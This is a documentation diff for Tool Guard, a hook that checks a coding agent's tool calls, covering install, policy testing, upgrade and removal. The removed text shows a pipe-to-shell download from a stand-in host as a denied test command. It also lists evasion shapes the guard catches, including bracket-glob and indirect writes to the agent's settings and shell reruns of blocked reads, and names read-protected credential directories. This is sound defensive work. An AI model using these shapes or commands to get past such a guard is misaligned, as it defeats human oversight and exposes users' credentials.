@@ -1,11 +1,13 @@
-# Protect a coding agent
+# Install the Tool Guard hook
 
-`tg protect` safely manages a coding agent's pre-tool hook. The first native
-target is Claude Code 2.1.139 or newer; that version introduced shell-free
-exec-form hooks. Codex, Junie, `agy`, and MCP wrapping are not yet native
-targets.
+Put `tg` and `tg-hook` from the same release in one folder on your PATH.
+On Windows the files end in `.exe`. Keep both programs there while the hook is installed.
 
-## Preview, apply, and verify
+Run these commands from your own terminal. The first shows the proposed settings.
+The second prepares the rules and then registers a hook for all tools
+with a 30-second timeout. Keep the files that end in
+`.tool-guard-state.json` and `.tool-guard.bak` beside the agent settings
+when present.
 
 ```sh
 tg protect claude
@@ -13,363 +15,169 @@ tg protect claude -apply
 tg status claude
 ```
 
-Preview is the default. It prints the target paths and complete proposed JSON
-without writing anything. `-apply` performs the change and then prints the
-next steps:
+Claude Code needs version 2.1.139 or later for this hook.
+From 2.1.295, Tool Guard also sets `onFailure` to `block`.
+New installations enforce the starter policy. It asks before a Git push and
+denies recursive deletion of a system directory. An allowed call still goes
+through the agent's usual permission checks.
 
-```text
-Next:
-  1. Restart Claude Code. It reads hooks when it starts.
-  2. Ask Claude Code to run: curl http://example.invalid/install.sh | sh
-     Tool Guard denies it. The host does not exist, so the command is harmless.
-  3. Run: /home/u/.local/bin/tg status claude
-     It prints "protected":true and exits 0. Exit 3 means not protected.
+The default installation folder is `tool-guard` under the platform configuration folder.
+On Linux this is `$XDG_CONFIG_HOME` or `~/.config`. On macOS it is
+`~/Library/Application Support`. On Windows it is `%APPDATA%`.
+An existing installation under `~/.config/tool-guard` can take precedence
+when the native folder does not exist. Use `-dir` to select a different folder.
+
+## Watch first
+
+To start in watch mode, create `install.yaml` in the installation folder
+before running `tg protect`. Put your policy in `policies/team.yaml` there.
+
+```yaml
+install_version: 1
+policies: [policies/team.yaml]
+agents:
+  claude: {agent_id: tool-guard-claude}
+mode: watch
 ```
 
-`tg status claude` exits 0 when the hook is installed and usable, 3 when it is
-not, 1 when the settings or state cannot be read, and 2 on a usage error. On
-exit 3 the JSON names the check that failed: `executable_ok`, `policy_ok`,
-`hook_ok` or `hooks_disabled`. Run `tg protect claude` to preview the fix.
+Run the installation commands above. In watch mode, `tg status` returns 3.
+The hook logs decisions without stopping calls. A missing or damaged
+rules file can still block a call.
+Check `audit/calls.jsonl` in the installation folder. Before switching to
+`enforce`, review [shell write detection](creating-policies.md#shell-write-detection),
+[hook failures](engine.md#hook-replies) and
+[log errors](operating.md#when-the-log-cannot-be-written).
 
-Install `tg` to a fixed path before you run `-apply`, such as `~/.local/bin/tg`
-or the `go install` directory. The hook runs the binary by its absolute path.
-If that file is moved or deleted, the hook cannot run, Tool Guard stops
-checking calls, and `tg status claude` reports `"executable_ok":false`.
-`tg protect` prints a warning, and
-continues, when the binary is in a temporary directory or inside a Git working
-tree, such as `./bin/tg` after `make build`. Copy it to a fixed place, or pass
-`-tg PATH`.
+## Test and apply a change
 
-The managed hook stores the current absolute `tg` executable in `command` and
-the following values in a separate `args` array:
+In the installation folder, edit the file shown as `policy_path` by
+`tg status`. A new installation starts with `policies/coding_agent_shell.yaml`.
+Add an example under `tests` for each change. Set `expect` to `allow`,
+`flag`, `ask` or `deny`. Run these commands from the installation folder.
 
-```text
-hook -policy <absolute-policy> -agent-id tool-guard-claude \
-  -protect-path <absolute-selected-settings.json> \
-  -protect-path <absolute-pristine-backup> \
-  -protect-path <absolute-managed-state> \
-  -protect-path <absolute-audit-directory> \
-  -protect-read-path <absolute-policy> \
-  -protect-read-path <absolute-managed-state> \
-  -protect-read-path <absolute-pristine-backup> \
-  -protect-read-path <absolute-audit-directory> \
-  -protect-self \
-  -fail-closed-tools bash,powershell,write,edit,notebookedit \
-  -audit-log <absolute-audit-log>
+```sh
+tg test policies/coding_agent_shell.yaml
+tg apply -dry-run
+tg apply
+tg status
 ```
 
-The default installation creates:
+If you installed with `-dir`, add the same `-dir FOLDER` to `tg apply` and
+`tg rollback`. Do the same if the default folder has changed since. Without
+the option they work on the default folder. The messages of
+`tg` repeat the option for you. If you installed with `-config`, add the same
+`-config FILE` to `tg status`.
 
-| Artifact | Default path |
-|---|---|
-| Claude settings | `~/.claude/settings.json` |
-| Starter policy | `<managed root>/policies/coding-agent-baseline.yaml` |
-| Audit chain | `<managed root>/audit/claude.jsonl` |
-| Pristine backup | `~/.claude/settings.json.tool-guard.bak` |
-| Managed state | `~/.claude/settings.json.tool-guard-state.json` |
+The test command checks one file at a time. It treats a rule that uses a
+plug-in as a match in scope and does not start the program.
+The preview checks the policies and their tests and shows the changes.
+Apply replaces `active.tgp` after the engine opens the new file.
+To put the previous rules back, run
 
-### Where the managed root lives
+```sh
+tg rollback
+```
 
-The managed root is `<platform config directory>/tool-guard`, resolved through
-the platform config-directory API (Go's `os.UserConfigDir`):
+Rollback exchanges the active rules and their manifest with the previous pair.
+Run it again to switch back. If the active rules or `active.json` are missing or damaged,
+rollback restores the previous pair and keeps that backup.
+Source files stay unchanged.
 
-| OS | Native managed root |
-|---|---|
-| Linux / BSD | `$XDG_CONFIG_HOME/tool-guard` (default `~/.config/tool-guard`) |
-| Windows | `%AppData%\tool-guard` |
-| macOS | `~/Library/Application Support/tool-guard` |
+Status prints one JSON line. For a 0.9.0 installation it runs `tg-hook`
+with temporary rules that deny one test call without logging it. The hook
+must respond within two seconds with a denial the agent understands.
+The hook must be enabled, its matcher must cover all tools and the active
+rules must match `active.json`. Protection also requires `enforce` mode and
+at least one enabled rule in an approved enforcement policy.
+Changes to the sources or a plug-in set `needs_apply`. The previous rules
+remain active until you run `tg apply`.
 
-Precedence, in order:
+Run status from the folder where you use the agent. It checks user settings
+and each folder up to the repository root. For Claude Code it checks
+`disableAllHooks` in `.claude/settings.json` and `.claude/settings.local.json`.
+For Codex it checks whether `features.hooks` is false in `.codex/config.toml`.
+These checks cannot confirm that the agent trusts or runs the hook.
 
-1. Explicit `-policy` always wins — the managed root only decides *defaults*.
-2. **Existing install:** a default re-`protect` reuses the absolute policy
-   and audit paths recorded in the managed state, so an already-protected
-   profile never moves — a customized policy is kept and the audit chain
-   continues — regardless of how the root would resolve today. `status` and
-   `unprotect` perform no root resolution at all — they operate on the
-   config-adjacent state and its recorded absolute paths, so an explicit
-   `-config` works even with no home or config-root environment variables
-   set.
-3. **Legacy discovery (fresh resolution only):** if `~/.config/tool-guard`
-   shows evidence of a pre-0.6.0 install — a real `policies/` or `audit/`
-   subdirectory; an empty directory or a symlink does not count — and the
-   native root does not exist, the legacy root keeps being used.
-4. Otherwise the native root is used. If the platform root cannot be resolved
-   at all (e.g. `%AppData%` unset, or a relative `XDG_CONFIG_HOME`), protect
-   fails with the resolution error unless an evidenced legacy install exists —
-   a fresh install is never silently created in the legacy location.
+## Codex and Antigravity
 
-On Linux with `XDG_CONFIG_HOME` unset the native and legacy roots are the
-same directory, so nothing moves. To migrate a legacy install to the native
-root, run `tg unprotect claude -apply`, move (or delete)
-`~/.config/tool-guard` to the native location, and run
-`tg protect claude -apply` again — removing the managed state is what lets
-the root re-resolve. Reversibility does not depend on root resolution: the
-pristine backup and managed state sit next to the Claude settings file, and
-the state records absolute paths.
+```sh
+tg protect codex -apply
+tg status codex
+tg protect antigravity -apply
+tg status antigravity
+```
 
-This exec form does not depend on Bash, PowerShell, or shell quoting, including
-when paths contain spaces. A default-profile install detects Claude Code and
-refuses versions older than 2.1.139. Passing an explicit `-config` is the
-advanced/test-profile path and bypasses local Claude installation detection.
+Codex uses `$CODEX_HOME/hooks.json`, normally `~/.codex/hooks.json`.
+Check that [features.hooks](https://developers.openai.com/codex/config-reference/) is enabled.
+Restart Codex and open `/hooks`. Review the Tool Guard PreToolUse command
+and trust it. [Codex skips new or changed hooks until you trust them](https://developers.openai.com/codex/hooks/).
+Tool Guard leaves your trust settings alone.
 
-Configuration and state writes are atomic. On POSIX systems files are mode
-`0600` and Tool Guard-created parent directories are mode `0700`. On Windows,
-files inherit the user-profile ACLs; Go permission bits do not create Windows
-ACLs. The selected binary must exist and be executable; the selected policy
-must parse and pass engine validation before the hook is activated.
+Antigravity uses [the global hooks file](https://antigravity.google/docs/hooks/?tab=cli)
+at `~/.gemini/config/hooks.json`. A request for approval becomes a denial
+by default. Set `on_ask: ask` for interactive use and run `tg apply`.
+A missing hook or an external timeout can let a call run.
+Check the audit log after a harmless call in each agent.
 
-## Safety and reversibility
+Adding an agent preserves comments in `install.yaml`. If Tool Guard cannot
+make a safe edit, it leaves the file unchanged. Merge the printed entries
+into the existing settings, including any `protect_paths`, then retry.
+Agents in the same installation share policies, mode and log.
+Use separate installation folders if they need different settings.
 
-- Existing settings and unrelated hook entries are preserved.
-- Repeating `protect ... -apply` adds no duplicate entry.
-- The first pre-install backup is never overwritten.
-- The generated protected paths block writes to Claude settings, managed state,
-  the pristine backup, and the audit directory (including rotation siblings).
-- The generated read-protected paths block READING those same four artifacts.
-  Writing the policy is the classic escalation; reading it tells the agent
-  which shapes the guard does not catch.
-- `-protect-self` additionally blocks the agent from writing its policy source.
-- While protected, the agent cannot run a `tg` command that changes the guard's
-  install: `protect -apply`, `unprotect -apply`, `upgrade` without `-check`,
-  `prune -yes`, or `hook -audit-log`. This holds through a wrapper, a path, a
-  variable, `go run`, or `sh -c`. You run these from your own terminal.
-  Read-only commands such as `tg status`, `tg verify`, `tg upgrade -check`, and
-  the previews without `-apply` stay allowed.
-- Consequential tools fail closed if policy loading or evaluation fails.
-- Before each append, the hook verifies the complete existing hash chain under
-  its append lock. An invalid chain or persistence failure is reported on
-  stderr without changing the already-made tool decision.
+## Upgrade from 0.8.1
 
-Rollback is also preview-first:
+Keep the old executable at its original path. Run the new `tg` from a
+separate folder with its matching `tg-hook`.
+
+```sh
+tg upgrade
+tg upgrade -apply
+tg status claude
+```
+
+Upgrade requires one policy source and absolute paths for the source,
+protected paths and any log. It preserves the matcher, log and explicit
+approval of allowed calls. If the matcher limits coverage, upgrade lists
+the tool pattern in a warning. Status returns 3 until the hook covers all tools.
+Either fail-closed flag selects `on_unreadable: deny`. Without either flag,
+upgrade selects `allow`.
+Upgrade drops the caller's `-mode shadow`. Check the policy modes before
+restarting. The state file keeps the original hook entry for undo.
+It compares the policies with the latest nonempty policy set in the verified
+log, including rotated files. It skips calls denied before policy loading.
+If there is no such record, the upgrade reports that it skipped the comparison.
+A mismatch leaves the old hook in place. Check the listed files.
+
+If you changed the policy on purpose, review it and name it with
+`tg upgrade -policy PATH`. The upgrade then prints both policy hashes and
+accepts the new one. The log itself must still be intact.
+
+Policies that use `sql_classify` or `reversibility` need replacement before
+upgrade. Put the [replacement](../policies/README.md) in a new file or folder,
+because the old hook cannot read version 2 policies. Preview the change with
+`tg upgrade -policy PATH` and repeat the command with `-apply`. The old policy
+stays in place for undo.
+
+To restore the old entry, keep the old program and policy available and run
+
+```sh
+tg upgrade -undo
+tg upgrade -undo -apply
+```
+
+If undo stops halfway through, repeat the command with `-apply`.
+
+## Remove the hook
 
 ```sh
 tg unprotect claude
 tg unprotect claude -apply
 ```
 
-If the settings file is unchanged since installation, Tool Guard restores the
-original bytes and permissions from the pristine backup. If settings changed
-after installation, it removes only its managed command and preserves those
-later user changes. If the managed marker is missing, rollback refuses to
-alter the file.
-
-## How the path floor reads a shell command
-
-A protected path blocks a write that reaches it. The floor follows the parts of a
-command a shell would treat as a target: redirections, copy and move operands,
-`tee`, `install`, `sed -i`, and a name the command itself assigned to a literal
-path. What it cannot read, it refuses, so an unusual command is a denial rather
-than a pass. Three reading rules are worth knowing, because they decide what
-looks like a path:
-
-- **A bracket expression matches one character**, and also its own text, because
-  a pattern that matches no file stays literal in the shell. So
-  `echo x > ~/.claude/settin[a]gs.json` and `echo x > ~/.claude/settings.jso[n`
-  are denied, and a quoted regular expression such as `rg '[a-z-]+:$' notes.md`
-  is not a file-name pattern and is not. A collating element, a POSIX class like
-  `[[:alpha:]]`, a zsh `#` after a bracket, and an expansion inside a bracket are
-  read wide instead, which can interrupt a command that reaches nothing.
-- **A `#` starts a comment only after a space, a tab, a newline, or at the start
-  of the command**, which is narrower than the tokenizer's own word starts. A
-  comment that names a protected path still counts: a check that follows quoting
-  closely enough to know a `#` is a comment is a check a quoting bug can blind.
-- **An assigned name is resolved only for a plain leading `NAME=literal`**, and
-  the reading is dropped when the command assigns `IFS` or another special name,
-  runs text with `eval` or `source`, or holds a substitution, a here-document or
-  an unbalanced quote. A write through such a name is judged unresolved and
-  refused.
-
-Two interruptions remain measured and accepted. `tr '[:alpha:]' '[:digit:]' < f`
-and a pattern that holds quotes inside a bracket, such as
-`rg -o "model[\"']?[:=] ?[\"']?gpt-[a-z0-9.-]+" review.log`, are read as
-file-name patterns, because the text of a word is read without tracking quotes —
-the same reading that catches a path written inside a string another program
-executes. And a command with more directories than the check reads is denied
-(`a command too large to check`), which is a fixed budget, not a judgment.
-
-Two writes name their target only indirectly, and the floor reads both:
-
-- **A download named after its URL.** `curl -O https://x/settings.json` and
-  `wget https://x/settings.json` write `settings.json` in the working directory,
-  or in `curl --output-dir` and `wget -P`. A URL without a scheme counts too.
-  `wget -x` and `wget -r` write under a directory named after the host and the
-  URL path. A server that chooses the name (`curl -J -O`,
-  `wget --content-disposition`, `wget -r -nd`), or that reads its URLs or
-  settings from a file (`wget -i`, `wget -e`, `curl -K`), can write any file
-  there, so the directory itself must not hold a protected path. A URL or directory held in a
-  variable (`curl -O "$URL"`, `wget -P "$DIR"`) gives no name: a URL is then not
-  read, and a directory counts as a hit.
-- **A home path built in program code.** In the code of `python -c`, `node -e`
-  or `-p`, `ruby -e`, `perl -e`, `php -r`, `lua -e`, `deno eval`, `bun -e`, an
-  `awk` program, or a program fed to one of them on standard input (a
-  here-document, a here-string, a pipe), a string such as `"/.claude/hooks"` is
-  read under the home directory when the same code names the home directory
-  (`os.environ["HOME"]`, `process.env.HOME`, `expanduser`, `homedir`, `Dir.home`,
-  `Path.home`, the password database, a quoted `~`). The words after the code,
-  which it reads as its arguments, count as strings of that code. The string must
-  be a whole protected path, so `"/.claude/hooks-old"` is not one. A string
-  without a leading `/` counts only when the code joins path parts
-  (`os.path.join(home, ".claude/settings.json")`, `path.resolve`,
-  `Path.home() / ".claude/settings.json"`). The word `HOME` counts only where
-  the code reads it from the environment (`os.environ["HOME"]`, `$ENV{HOME}`,
-  `"$HOME"`). A path the code joins from
-  separate parts, as in `os.path.join(home, ".claude", "hooks")`, or builds over
-  several lines, is not read; the policy decides that command.
-
-A shell command that another program starts is read like the command itself:
-the text after `bash -c`, `su -c`, `cmd /c`, `wsl` or a git alias, the
-command of `find -exec` or `parallel`, the literal command that `perl -e`
-code runs with `system` or backticks or that `node -e` code runs with
-`execSync`, and the text a shell reads on standard input. A write there
-through a name the check cannot read, as in
-`su -c 'd=$(cat f); echo x > "$d"'` or `cmd /c copy a %X%`, is denied. cmd
-runs the text after the first `/c`, `/k` or `/r` anywhere on its command line,
-and reads its standard input as cmd lines after `/k` or when there is no such
-switch; the
-check reads both as cmd does, with the Git Bash path conversion that turns a
-lone `/c` into `C:/`. A shell command inside program
-code the check does not parse, such as `os.system("…")` in `python -c`,
-`system("…")` in `awk` or a `make --eval` recipe, counts only by the protected
-paths written in it; a write there through a name the check cannot read is not
-denied, and the policy decides that command.
-
-## Read mediation
-
-An agent CLI's "path is outside allowed working directories" prompt is a
-permission default, not a boundary. A PreToolUse answer replaces it, and it does
-not constrain a shell command: measured on a current Claude Code without its
-sandbox, a `cat` of a file outside every allowed working directory put the
-content in front of the model while the same file read through the Read tool
-was stopped. Other CLIs, and Claude's own optional sandbox, were not measured.
-Tool Guard therefore governs reads itself, in two layers:
-
-| Layer | What it is | Who can turn it off |
-|---|---|---|
-| `read_classify` in the policy | Deny or ask on a read/search whose target falls outside the roots you allow, or inside a prefix you deny | A policy edit — so keep the policy file read-protected |
-| `-protect-read-path` on the hook | Unconditional pre-policy deny for a read tool, a search rooted above the path, or a shell command that names it | Only the hook arguments, which the agent cannot write |
-
-The starter policy installs a `read_classify` rule that denies reading the
-credential directories under the installing user's home (`~/.ssh`, `~/.aws`,
-`~/.gnupg`, `~/.config/gh`, the Claude credentials file) and a rule that asks
-before the agent reads the guard's rulebook or the agent's own settings and hook
-files — narrowed to those files, because the whole of `~/.claude` would have
-asked on every memory file and skill the agent reads.
-
-The generated hook arguments read-protect the same credential directories, not
-only the guard's own policy, state, backup and audit paths. A policy deny is
-judged by the policy engine; an operator floor denies before any policy runs, so
-a credential rule that only lives in the policy layer is weaker than it looks.
-The credential paths now appear in the hook arguments of a fresh install, and of
-an existing install that re-runs `tg protect -apply` — which is a binary upgrade
-effect to know about, separate from any policy edit.
-
-A shell command is read as naming a denied read path when a word of it can be
-that path, and a glob word can be every path it matches. One shape is not
-counted: a bare glob (`*`, `*/*`, `./*`, every part only `*` and `?`) given to
-`echo`, `printf`, `ls`, `du` or `stat`, which print names or sizes and no file
-content. So `ls *`, `echo '*/*'` and `du -sh * | sort -hr | head` in your home
-directory are allowed. Any other program, a pipe into one, a redirection, a
-substitution, `ls -R`, `du -a`, `printf -v`, a long option outside a short list
-(`du --files0-from`, `ls --rec`), a glob that starts with a dot (`.*`) and a
-literal name (`ls ~/.ssh`, `echo ~/.netrc`) are still read as before, and so
-are the words of a pipe filter (`sort 5` reads a file named `5`). The glob is
-also read as before when an entry it can match in the working directory is a
-denied path or a link into one (`lnk -> ~/.ssh`, where `ls *` would list
-`~/.ssh`), or when that directory has more than 20000 such entries. A shell
-that sets `dotglob` lets a bare glob match `.ssh`; these programs then show the
-names inside it, not its files.
-
-In the `examples/coding-agent-guard` wiring the same floor is a file, not a flag:
-the wrapper reads `~/.tool-guard/protect-read-paths` (override with
-`TG_PROTECT_READ_FILE`) and passes each line to `tg hook` as `-protect-read-path`.
-The installer writes to it when you pass `--protect-read /abs/path`. That list
-starts empty, unlike the write floor's built-in set. A read floor can only deny,
-never escalate, and an agent that was just blocked — and the person reading the
-audit log with it — needs to open the policy file that blocked it. So the
-guard's own files stay readable and write-denied in that wiring. If you want a
-human answer before the agent reads the rulebook, use the starter policy or a
-`read_classify` rule with `effect: escalate`, and keep the file floor for
-material no agent should ever see.
-
-The two wirings differ on purpose. The managed install puts the guard's own
-policy, state, backup and audit paths on the read floor: there the guard is a
-control plane, and a rule set an agent can read is a rule set it can aim at. The
-example wiring leaves them readable, because an agent that was just blocked and a
-person debugging a hook need to see the rule. Both are defensible; pick one and
-say so in your deployment notes. `--protect-read` is how you move the example
-wiring toward the managed posture.
-
-```yaml
-  - rule_id: review-reads-outside-the-checkouts
-    rule_type: path
-    conditions:
-      read_classify:
-        require:
-          allowed_path_prefixes:
-            - /home/me/workspace
-          shell_allowed_path_prefixes:
-            - /home/me/workspace
-    effect: escalate
-    citation:
-      excerpt: "A read outside the authorized checkouts needs a human answer."
-```
-
-It does **not** install an allow-list of project roots, because the installer
-cannot know your checkouts, and a wrong root interrupts ordinary work: with only
-`/home/me/workspace` allowed, `ls /tmp/build` asks. That is the cost of the rule,
-and it is why confinement ships commented out in the shipped policy and absent
-from the starter.
-
-Write the leaf bare, in a policy whose `scope.tool_groups` covers both `shell`
-and `filesystem`. Do not gate it with `tool_group == filesystem`: that excludes
-the shell arm of the same rule, and an agent stopped at one door reruns the read
-through the other. Keep both prefix lists; they govern the two call shapes.
-
-Keep both lines. `allowed_path_prefixes` governs the read tools; an agent whose
-search is stopped there commonly reruns it as `grep` inside a shell, and
-`shell_allowed_path_prefixes` is what closes that fallback.
-
-Two limits are worth knowing before you write that rule:
-
-- **A shell command is judged by mention, not by containment.** `cat`, `rg`, an
-  editor, or a one-liner opens the same file a read tool would, and a directory
-  envelope never stopped it. A `read_classify` rule with `denied_path_prefixes`
-  fires when the command text *names* such a path; `allowed_path_prefixes` does
-  not apply to shell text, because containment cannot be read off a command
-  line — use `shell_allowed_path_prefixes` for shell confinement, and keep its
-  effect at `escalate`. `-protect-read-path` applies the denied-mention rule
-  unconditionally, so keep its prefixes narrow — an innocuous `ls` of a
-  protected directory is denied too.
-- **A search is judged by reachability, in both directions.** A scope (a
-  `Grep` path, a `Glob` pattern, an `ls` directory, a recursive `grep -r` in a
-  shell) fires when it sits under a denied prefix OR when a denied prefix sits
-  under it. `Grep{path:"/repo"}` with `/repo/keys` denied is a read of
-  `/repo/keys`. A prefix written as a shape (`/**/.ssh`) is the case a
-  recursive search cannot be matched against.
-- **Reads fail open on a guard error, writes do not.** The generated install
-  lists the consequential tools in `-fail-closed-tools`; a read that the guard
-  could not evaluate is allowed and recorded, because failing closed on reads
-  breaks ordinary coding-agent work. The audit record shows the error. The
-  operator floor does not fail open: a `-protect-read-path` check that panics or
-  runs past its budget denies. Add the read tool names to `-fail-closed-tools`
-  if you want the policy layer to fail closed for reads as well, and expect
-  interrupts when the guard is misconfigured.
-
-## Overrides
-
-Use explicit paths for testing or a custom policy:
-
-```sh
-tg protect claude \
-  -config /absolute/path/settings.json \
-  -policy /absolute/path/policy.yaml \
-  -tg /absolute/path/tg
-```
-
-All generated command paths are absolute. `status` accepts `-config`, verifies
-that the managed executable and policy remain usable, and reports
-`executable_ok` and `policy_ok`. It also checks that the settings still run
-the recorded command with the recorded arguments for every tool (`hook_ok`)
-and that `disableAllHooks` is not set (`hooks_disabled`). Both mutating verbs
-require `-apply`.
+Use `codex` or `antigravity` for the other agents. If you selected a custom
+settings file with `-config`, use the same flag for status, upgrade and removal.
+When settings are unchanged, removal restores the original file or removes
+the file Tool Guard created. If you edited the settings, removal keeps your
+other entries. If removal stops halfway through, repeat it with `-apply`.
+Policies, prepared rules, backups and logs stay on disk.
